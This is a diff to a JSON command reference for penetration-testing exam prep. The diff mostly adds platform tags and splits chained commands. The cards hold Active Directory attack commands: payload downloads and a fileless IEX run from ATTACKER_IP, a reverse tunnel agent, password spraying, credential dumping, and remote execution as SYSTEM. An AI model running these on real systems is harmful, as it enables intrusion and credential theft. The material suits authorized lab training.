@@ -13621,8 +13621,8 @@
     "explanation": "netstat where ss is absent, falling back to ss if netstat is the one missing. Same information, older tool"
    },
    {
-    "cmd": "chisel server -p 8000 --reverse",
-    "explanation": "Chisel server in reverse mode, for a target with no SSH credentials. Run this first and leave it running",
+    "cmd": "~/evil/chisel server -p 8000 --reverse",
+    "explanation": "Chisel server in reverse mode, for a target with no SSH credentials. Run this first and leave it running. chisel is not on PATH here: the Linux binary is ~/evil/chisel and the matching chisel.exe sits beside it (client and server versions must match or the handshake fails silently)",
     "note": "chisel is not in a stock Kali install, and the client and server versions must match or the handshake fails silently.",
     "env": "kali"
    },
@@ -13632,7 +13632,7 @@
     "note": "Runs on the target, so the binary has to get there first and be the right architecture. ATTACKER_IP must be reachable outbound from the target."
    }
   ],
-  "install": "chisel is not on this Kali: download the Linux and Windows release binaries from https://github.com/jpillora/chisel before the exam. ligolo-ng IS installed (ligolo-proxy / ligolo-agent) and is what PEN-200 teaches - the pivoting reference card has the full recipe.",
+  "install": "chisel is not an installed package on this Kali: ~/evil/chisel (Linux, v1.10.1) and ~/evil/chisel.exe (Windows) are staged and match. Client and server versions must match. Ligolo-ng is installed and is the mentors' tool - use it first.",
   "seeAlso": [
    {
     "id": "v3-pivot-0",
@@ -20718,8 +20718,8 @@
   "description": "If Ligolo isn't available, use chisel or SSH tunnels.",
   "commands": [
    {
-    "cmd": "chisel server -p 8000 --reverse",
-    "explanation": "Chisel server on Kali in reverse mode, so the target connects out to you rather than the other way round",
+    "cmd": "~/evil/chisel server -p 8000 --reverse",
+    "explanation": "Chisel server on Kali in reverse mode, so the target connects out to you rather than the other way round. chisel is not on PATH here: the Linux binary is ~/evil/chisel and the matching chisel.exe sits beside it (client and server versions must match or the handshake fails silently)",
     "env": "kali"
    },
    {
@@ -20860,7 +20860,7 @@
   "conditional": {
    "when": "ligolo is unavailable or will not run, or the pivot is a Linux host whose SSH you can authenticate to"
   },
-  "install": "The chisel package is in Kali, but you also need a chisel binary built for the target's OS and architecture - collect both before exam day. sshuttle may need installing separately. chisel is NOT on this Kali: sudo apt install chisel (or the GitHub release, same binary for Kali and the Windows target). Ligolo-ng is installed and is the mentors' tool - use it first.",
+  "install": "chisel is not an installed package on this Kali: ~/evil/chisel (Linux, v1.10.1) and ~/evil/chisel.exe (Windows) are staged and match. Client and server versions must match. Ligolo-ng is installed and is the mentors' tool - use it first.",
   "priority": 11,
   "seeAlso": null
  },
@@ -21127,16 +21127,29 @@
     "explanation": "Builds an /etc/hosts file from the domain itself. Kerberos needs names, not addresses, so do this before anything Kerberos-shaped"
    },
    {
-    "cmd": "net user /domain; net group /domain; net user \"<USER>\" /domain",
-    "explanation": "Domain users and groups with nothing uploaded. First thing to run from a Windows foothold - but net does not expand nested groups"
+    "cmd": "net user /domain",
+    "explanation": "Domain users with nothing uploaded - first thing to run from a Windows foothold. One line each: ; is not a separator in cmd and & is not one in PowerShell",
+    "env": "windows"
+   },
+   {
+    "cmd": "net group /domain",
+    "explanation": "Domain groups. net does not expand nested groups",
+    "env": "windows"
+   },
+   {
+    "cmd": "net user \"<USER>\" /domain",
+    "explanation": "One account in full: groups, last logon, password age",
+    "env": "windows"
    },
    {
     "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerView.ps1; Get-NetUser | select cn,pwdlastset,lastlogon; Get-NetComputer | select dnshostname,operatingsystem\"",
-    "explanation": "PowerView does expand nested groups, and gives OS and last-logon for every computer in one pass"
+    "explanation": "PowerView does expand nested groups, and gives OS and last-logon for every computer in one pass",
+    "env": "windows"
    },
    {
     "cmd": "powershell -c \"([adsi]'').distinguishedName; [System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()\"",
-    "explanation": "The domain and its PDC with no tooling at all - .NET only, when nothing can be uploaded"
+    "explanation": "The domain and its PDC with no tooling at all - .NET only, when nothing can be uploaded",
+    "env": "windows"
    },
    {
     "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(objectClass=user)' sAMAccountName description",
@@ -21563,7 +21576,8 @@
     "explanation": "On the box: SharpHound from the shared drive",
     "section": "FROM KALI",
     "route": "RDP",
-    "fallback": true
+    "fallback": true,
+    "env": "windows"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
@@ -21571,14 +21585,16 @@
     "section": "FROM KALI",
     "route": "RDP",
     "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil",
+    "env": "windows"
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/SharpHound.exe -OutFile C:\\Windows\\Temp\\sh.exe\"",
     "explanation": "The PowerShell form",
     "section": "FROM KALI",
     "route": "RDP",
-    "fallback": true
+    "fallback": true,
+    "env": "windows"
    },
    {
     "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/SharpHound.exe C:\\Windows\\Temp\\sh.exe",
@@ -21588,7 +21604,8 @@
      "cmd (rev shell)",
      "PowerShell (evil-winrm)"
     ],
-    "fallback": true
+    "fallback": true,
+    "env": "windows"
    },
    {
     "section": "FROM KALI",
@@ -21607,7 +21624,8 @@
      "cmd (rev shell)"
     ],
     "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file"
+    "useWhen": "certutil is blocked or Defender deleted the file",
+    "env": "windows"
    },
    {
     "section": "FROM KALI",
@@ -21617,7 +21635,8 @@
     "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
     "route": [
      "PowerShell (evil-winrm)"
-    ]
+    ],
+    "env": "windows"
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\sh.exe (echo OK) else (echo MISSING)\"",
@@ -21630,21 +21649,24 @@
     "explanation": "Run it - the zip lands in the current directory",
     "section": "FROM KALI",
     "note": "Match the SharpHound version to your BloodHound version: CE and legacy need different builds.",
-    "fallback": true
+    "fallback": true,
+    "env": "windows"
    },
    {
     "cmd": "powershell -ep bypass -c \"Import-Module .\\Sharphound.ps1; Invoke-BloodHound -CollectionMethod All -OutputDirectory C:\\Users\\Public\\ -OutputPrefix audit\"",
     "explanation": "Collect from the host itself, which is the course method and the only one that works without a route back to Kali",
     "section": "FROM KALI",
     "fallback": true,
-    "useWhen": "you have Sharphound.ps1 on the box instead of the EXE"
+    "useWhen": "you have Sharphound.ps1 on the box instead of the EXE",
+    "env": "windows"
    },
    {
     "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerView.ps1; Find-LocalAdminAccess; Get-NetSession -ComputerName <HOST>\"",
     "explanation": "Where your user is already a local admin, and who is logged on. Neither needs BloodHound",
     "section": "FROM KALI",
     "fallback": true,
-    "useWhen": "BloodHound is not up yet - find local admin access and sessions with PowerView"
+    "useWhen": "BloodHound is not up yet - find local admin access and sessions with PowerView",
+    "env": "windows"
    },
    {
     "cmd": "sudo docker compose -f /opt/bloodhound/docker-compose.yml up -d",
@@ -22173,7 +22195,8 @@
   "alternatives": [
    {
     "cmd": "net accounts /domain",
-    "explanation": "Lockout threshold and observation window straight from the domain, before you spray anything"
+    "explanation": "Lockout threshold and observation window straight from the domain, before you spray anything",
+    "env": "windows"
    },
    {
     "cmd": "nxc smb $DC_IP -u ~/loot/domain_users.txt -p 'Password123!' -d domain.local --continue-on-success",
@@ -22401,7 +22424,8 @@
   "alternatives": [
    {
     "cmd": "net use \\\\<DC_HOST>\\sysvol",
-    "explanation": "The middle step people skip: a network action inside the pth process is what turns the hash into a Kerberos ticket. klist afterwards to confirm one exists"
+    "explanation": "The middle step people skip: a network action inside the pth process is what turns the hash into a Kerberos ticket. klist afterwards to confirm one exists",
+    "env": "windows"
    },
    {
     "cmd": "impacket-wmiexec -k -no-pass domain.local/user@target.domain.local",
@@ -23124,7 +23148,8 @@
    {
     "cmd": "Set-DomainUserPassword -Identity targetuser -AccountPassword (ConvertTo-SecureString 'NewPassword123!' -AsPlainText -Force)",
     "explanation": "[WIN · PowerView] Reset the password from a domain-joined Windows host with PowerView",
-    "note": "Needs PowerView.ps1 on that host — it ships with Kali at /usr/share/windows-resources/powersploit/Recon/PowerView.ps1. Defender flags PowerSploit."
+    "note": "Needs PowerView.ps1 on that host — it ships with Kali at /usr/share/windows-resources/powersploit/Recon/PowerView.ps1. Defender flags PowerSploit.",
+    "env": "windows"
    }
   ],
   "conditional": {
@@ -23337,7 +23362,8 @@
   "alternatives": [
    {
     "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerView.ps1; Get-ObjectAcl -Identity '<GROUP>' | ? {$_.ActiveDirectoryRights -eq 'GenericAll'} | select SecurityIdentifier,ActiveDirectoryRights\"",
-    "explanation": "ACL enumeration from the host. Convert-SidToName turns the SID column into names you recognise"
+    "explanation": "ACL enumeration from the host. Convert-SidToName turns the SID column into names you recognise",
+    "env": "windows"
    }
   ],
   "priority": 10,
@@ -23635,7 +23661,8 @@
    {
     "cmd": "Get-ADComputer -Filter * -Properties ms-MCS-AdmPwd | Where-Object {$_.'ms-MCS-AdmPwd' -ne $null} | Select Name,ms-MCS-AdmPwd",
     "explanation": "[WIN · AD module] Read LAPS from a domain-joined Windows host with the ActiveDirectory module",
-    "note": "Needs RSAT / the AD PowerShell module on that host, and it likewise only reads the legacy attribute."
+    "note": "Needs RSAT / the AD PowerShell module on that host, and it likewise only reads the legacy attribute.",
+    "env": "windows"
    }
   ],
   "conditional": {
@@ -23857,8 +23884,19 @@
     "explanation": "Command execution as SYSTEM with a local admin credential. -X runs PowerShell; --exec-method picks the transport when the default is blocked"
    },
    {
-    "cmd": "sc \\\\\\\\<HOST> create svc binpath= \"cmd /c <CMD>\" start= auto && sc \\\\\\\\<HOST> start svc",
-    "explanation": "Remote service creation with nothing uploaded - the fallback when WinRM, WMI and DCOM are all refused. Note the space after each equals sign, and delete the service afterwards"
+    "cmd": "sc \\\\<HOST> create svc binpath= \"cmd /c <CMD>\" start= auto",
+    "explanation": "Remote service creation with nothing uploaded - the fallback when WinRM, WMI and DCOM are all refused. Note the space after each equals sign. Three lines, not an & chain: the binpath quotes do not survive a cmd /c wrapper from PowerShell",
+    "env": "windows"
+   },
+   {
+    "cmd": "sc \\\\<HOST> start svc",
+    "explanation": "Start it: the command runs as SYSTEM on <HOST>, the start itself reports a timeout - that is normal for a non-service binary",
+    "env": "windows"
+   },
+   {
+    "cmd": "sc \\\\<HOST> delete svc",
+    "explanation": "Delete the service afterwards",
+    "env": "windows"
    },
    {
     "cmd": "winrs -r:<HOST> -u:<USER> -p:<PASS> \"cmd /c hostname & whoami\"",
@@ -23866,11 +23904,13 @@
    },
    {
     "cmd": "wmic /node:<HOST> /user:<USER> /password:<PASS> process call create \"<CMD>\"",
-    "explanation": "WMI over RPC 135 as a local admin - the course lateral move when 5985 is closed"
+    "explanation": "WMI over RPC 135 as a local admin - the course lateral move when 5985 is closed",
+    "env": "windows"
    },
    {
     "cmd": "powershell -c \"[System.Activator]::CreateInstance([type]::GetTypeFromProgID('MMC20.Application.1','<HOST>')).Document.ActiveView.ExecuteShellCommand('cmd',$null,'/c <CMD>','7')\"",
-    "explanation": "DCOM through MMC20. The quietest of the three and the one that survives when the others are blocked"
+    "explanation": "DCOM through MMC20. The quietest of the three and the one that survives when the others are blocked",
+    "env": "windows"
    }
   ],
   "install": "nxc_plus (two alternatives) is not a stock Kali package - see its own card. Impacket, NetExec and evil-winrm are all stock.",
@@ -25761,7 +25801,8 @@
     "cmd": "copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe",
     "explanation": "On the box: the agent from the shared drive",
     "section": "UPLOAD",
-    "route": "WIN · RDP"
+    "route": "WIN · RDP",
+    "env": "windows"
    },
    {
     "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe C:\\Windows\\Temp\\agent.exe",
@@ -25769,14 +25810,16 @@
     "section": "UPLOAD",
     "route": "WIN · RDP",
     "fallback": true,
-    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
+    "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil",
+    "env": "windows"
    },
    {
     "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe\"",
     "explanation": "The PowerShell form",
     "section": "UPLOAD",
     "route": "WIN · RDP",
-    "fallback": true
+    "fallback": true,
+    "env": "windows"
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
@@ -25788,19 +25831,22 @@
     "cmd": "taskkill /F /IM agent.exe 2>nul",
     "section": "RUN",
     "route": "WIN · RDP",
-    "explanation": "Clear any stale agent from a previous attempt"
+    "explanation": "Clear any stale agent from a previous attempt",
+    "env": "windows"
    },
    {
     "cmd": "C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
     "section": "RUN",
     "route": "WIN · RDP",
-    "explanation": "Run it in its own cmd window. -ignore-cert because the proxy certificate is self-signed"
+    "explanation": "Run it in its own cmd window. -ignore-cert because the proxy certificate is self-signed",
+    "env": "windows"
    },
    {
     "cmd": "iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe",
     "section": "UPLOAD",
     "route": "WIN · PowerShell rev shell",
-    "explanation": "Pull the agent from your HTTP server"
+    "explanation": "Pull the agent from your HTTP server",
+    "env": "windows"
    },
    {
     "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)\"",
@@ -25812,25 +25858,29 @@
     "cmd": "Get-Process agent -ErrorAction SilentlyContinue | Stop-Process -Force",
     "section": "RUN",
     "route": "WIN · PowerShell rev shell",
-    "explanation": "Kill any stale agent first"
+    "explanation": "Kill any stale agent first",
+    "env": "windows"
    },
    {
     "cmd": "Start-Process -FilePath C:\\Windows\\Temp\\agent.exe -ArgumentList \"-connect ATTACKER_IP:11601 -ignore-cert\" -WindowStyle Hidden",
     "section": "RUN",
     "route": "WIN · PowerShell rev shell",
-    "explanation": "Start it backgrounded, so the shell you are in does not hang"
+    "explanation": "Start it backgrounded, so the shell you are in does not hang",
+    "env": "windows"
    },
    {
     "cmd": "Get-Process agent",
     "section": "RUN",
     "route": "WIN · PowerShell rev shell",
-    "explanation": "Confirm it is running before you go to the proxy console"
+    "explanation": "Confirm it is running before you go to the proxy console",
+    "env": "windows"
    },
    {
     "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe C:\\Windows\\Temp\\agent.exe",
     "explanation": "Pull the agent from ~/evil (http.server 8081 above)",
     "section": "UPLOAD",
-    "route": "WIN · cmd rev shell"
+    "route": "WIN · cmd rev shell",
+    "env": "windows"
    },
    {
     "cmd": "curl http://ATTACKER_IP:8081/agent.exe -o C:\\Windows\\Temp\\agent.exe",
@@ -25850,13 +25900,15 @@
     "cmd": "taskkill /F /IM agent.exe 2>nul",
     "explanation": "Kill a stale agent from an earlier attempt first - two agents on one proxy confuse the session list",
     "section": "RUN",
-    "route": "WIN · cmd rev shell"
+    "route": "WIN · cmd rev shell",
+    "env": "windows"
    },
    {
     "cmd": "start /b C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
     "explanation": "start /b runs it in the background: a foreground agent takes the reverse shell with it and you lose the prompt until it dies",
     "section": "RUN",
-    "route": "WIN · cmd rev shell"
+    "route": "WIN · cmd rev shell",
+    "env": "windows"
    },
    {
     "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
@@ -25868,7 +25920,8 @@
     "cmd": "iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe",
     "section": "UPLOAD",
     "route": "WIN · evil-winrm",
-    "explanation": "At the prompt: pull the agent from your HTTP server. More reliable than evil-winrm's own upload"
+    "explanation": "At the prompt: pull the agent from your HTTP server. More reliable than evil-winrm's own upload",
+    "env": "windows"
    },
    {
     "cmd": "upload agent.exe C:/Windows/Temp/agent.exe",
@@ -25889,19 +25942,22 @@
     "cmd": "Get-Process agent -ErrorAction SilentlyContinue | Stop-Process -Force",
     "section": "RUN",
     "route": "WIN · evil-winrm",
-    "explanation": "Kill any stale agent first"
+    "explanation": "Kill any stale agent first",
+    "env": "windows"
    },
    {
     "cmd": "Start-Process -FilePath C:\\Windows\\Temp\\agent.exe -ArgumentList \"-connect ATTACKER_IP:11601 -ignore-cert\" -WindowStyle Hidden",
     "section": "RUN",
     "route": "WIN · evil-winrm",
-    "explanation": "Start it backgrounded - running it in the foreground hangs the WinRM shell"
+    "explanation": "Start it backgrounded - running it in the foreground hangs the WinRM shell",
+    "env": "windows"
    },
    {
     "cmd": "Get-Process agent",
     "section": "RUN",
     "route": "WIN · evil-winrm",
-    "explanation": "Confirm it is running before you go to the proxy console"
+    "explanation": "Confirm it is running before you go to the proxy console",
+    "env": "windows"
    },
    {
     "cmd": "cd ~/evil && smbclient //$IP/C$ -U '<USER>%<PASS>' -c 'put agent.exe Windows\\Temp\\agent.exe'",
@@ -27245,7 +27301,8 @@
    },
    {
     "cmd": "powershell -ep bypass -c \"IEX(New-Object Net.WebClient).DownloadString('http://ATTACKER_IP:8081/script.ps1')\"",
-    "explanation": "Runs on the Windows target. Pulls a script from your Kali and runs it without writing it to disk"
+    "explanation": "Runs on the Windows target. Pulls a script from your Kali and runs it without writing it to disk",
+    "env": "windows"
    }
   ],
   "links": [
@@ -27495,7 +27552,8 @@
    },
    {
     "cmd": "powershell -ep bypass -enc <BASE64_STRING>",
-    "explanation": "Runs on the Windows target. Executes the encoded command, which gets quoting and simple string matching out of the way"
+    "explanation": "Runs on the Windows target. Executes the encoded command, which gets quoting and simple string matching out of the way",
+    "env": "windows"
    }
   ],
   "links": [
@@ -28919,7 +28977,8 @@
   "alternatives": [
    {
     "cmd": "powershell -ep bypass -f markad-standalone.ps1 -Auto -Wordlist rockyou.txt",
-    "explanation": "On the Windows target with Rubeus.exe and mimikatz.exe under C:\\Tools: Kerberoast, AS-REP, then LSASS, SAM, DPAPI and DCSync if admin, with hashes split per hashcat mode and the crack command printed. -Man prints the raw Rubeus and mimikatz commands and runs nothing"
+    "explanation": "On the Windows target with Rubeus.exe and mimikatz.exe under C:\\Tools: Kerberoast, AS-REP, then LSASS, SAM, DPAPI and DCSync if admin, with hashes split per hashcat mode and the crack command printed. -Man prints the raw Rubeus and mimikatz commands and runs nothing",
+    "env": "windows"
    },
    {
     "cmd": "markreport proof -m $HOSTNAME -k proof.txt -v '<FLAG>' && markreport shot -m $HOSTNAME -t proof && markreport status",
@@ -28927,11 +28986,13 @@
    },
    {
     "cmd": "powershell -ep bypass -f markroast.ps1 -Auto -Scope all",
-    "explanation": "Kerberoast and AS-REP only, any domain user, no admin: RC4 and AES hashes into separate files by hashcat mode"
+    "explanation": "Kerberoast and AS-REP only, any domain user, no admin: RC4 and AES hashes into separate files by hashcat mode",
+    "env": "windows"
    },
    {
     "cmd": "powershell -ep bypass -f markkatz.ps1 -Auto -Module all",
-    "explanation": "Local admin: mimikatz LSASS, SAM and DPAPI dumps reformatted into per-user tables"
+    "explanation": "Local admin: mimikatz LSASS, SAM and DPAPI dumps reformatted into per-user tables",
+    "env": "windows"
    },
    {
     "cmd": "marktunnel proxychains --port 1080 --write",
